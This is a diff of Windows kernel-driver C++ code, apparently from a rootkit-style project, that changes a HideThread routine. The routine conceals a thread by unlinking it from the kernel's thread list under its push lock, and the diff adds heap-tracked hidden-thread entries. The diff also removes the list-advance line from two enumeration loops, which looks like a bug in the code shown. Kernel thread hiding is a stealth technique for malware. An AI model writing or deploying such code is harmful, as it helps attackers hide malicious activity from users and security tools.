@@ -70,7 +70,6 @@ _IRQL_requires_max_(APC_LEVEL)
 NTSTATUS ThreadHandler::HideThread(_In_ ULONG tid) {
 	PETHREAD targetThread;
 	NTSTATUS status = STATUS_SUCCESS;
-	HiddenThreadEntry thread = { 0 };
 	ULONG threadListEntryOffset = GetThreadListEntryOffset();
 	ULONG lockOffset = GetThreadLockOffset();
 
@@ -95,27 +94,38 @@ NTSTATUS ThreadHandler::HideThread(_In_ ULONG tid) {
 		ObDereferenceObject(targetThread);
 		return STATUS_NOT_FOUND;
 	}
+	HiddenThreadEntry* trackedThread = AllocateMemory<HiddenThreadEntry*>(sizeof(HiddenThreadEntry));
+	if (!trackedThread) {
+		ObDereferenceObject(targetThread);
+		return STATUS_INSUFFICIENT_RESOURCES;
+	}
+	trackedThread->Tid = tid;
+	trackedThread->Pid = HandleToULong(owningPid);
 
 	// Using the ThreadListEntry lock to avoid accessing problems.
 	PLIST_ENTRY threadListEntry = reinterpret_cast<PLIST_ENTRY>(reinterpret_cast<ULONG_PTR>(targetThread) + threadListEntryOffset);
 	PEX_PUSH_LOCK listLock = reinterpret_cast<PEX_PUSH_LOCK>(reinterpret_cast<ULONG_PTR>(targetThread) + lockOffset);
 
 	ExAcquirePushLockExclusive(listLock);
-	__try {
-		RemoveEntryList(threadListEntry);
+	if (FindThread(tid, ThreadType::Hidden)) {
+		status = STATUS_OBJECT_NAME_COLLISION;
 	}
-	__except (EXCEPTION_EXECUTE_HANDLER) {
-		status = STATUS_UNSUCCESSFUL;
-	}
-
-	if (NT_SUCCESS(status)) {
-		thread.OriginalEntry = threadListEntry;
-		thread.Tid = tid;
-		thread.Pid = HandleToULong(owningPid);
-		status = AddHiddenThread(thread) ? STATUS_SUCCESS : STATUS_UNSUCCESSFUL;
+	else {
+		__try {
+			RemoveEntryList(threadListEntry);
+		}
+		__except (EXCEPTION_EXECUTE_HANDLER) {
+			status = GetExceptionCode();
+		}
+		if (NT_SUCCESS(status)) {
+			trackedThread->OriginalEntry = threadListEntry;
+			AddEntry<ThreadList, HiddenThreadEntry>(&hiddenThreads, trackedThread);
+		}
 	}
 	ExReleasePushLockExclusive(listLock);
 	ObDereferenceObject(targetThread);
+	if (!NT_SUCCESS(status))
+		FreeVirtualMemory(trackedThread);
 	return status;
 }
 
@@ -388,7 +398,6 @@ bool ThreadHandler::ListProtectedThreads(_Inout_ IoctlThreadList* threadList, _I
 		if (item)
 			threadList->Threads[count] = item->Tid;
 		count++;
-		currentEntry = currentEntry->Flink;
 	}
 	threadList->Count = count;
 	return true;
@@ -434,7 +443,6 @@ bool ThreadHandler::ListHiddenThreads(_Inout_ IoctlThreadList* threadList, _In_ 
 		if (item)
 			threadList->Threads[count] = item->Tid;
 		count++;
-		currentEntry = currentEntry->Flink;
 	}
 	threadList->Count = count;
 	return true;
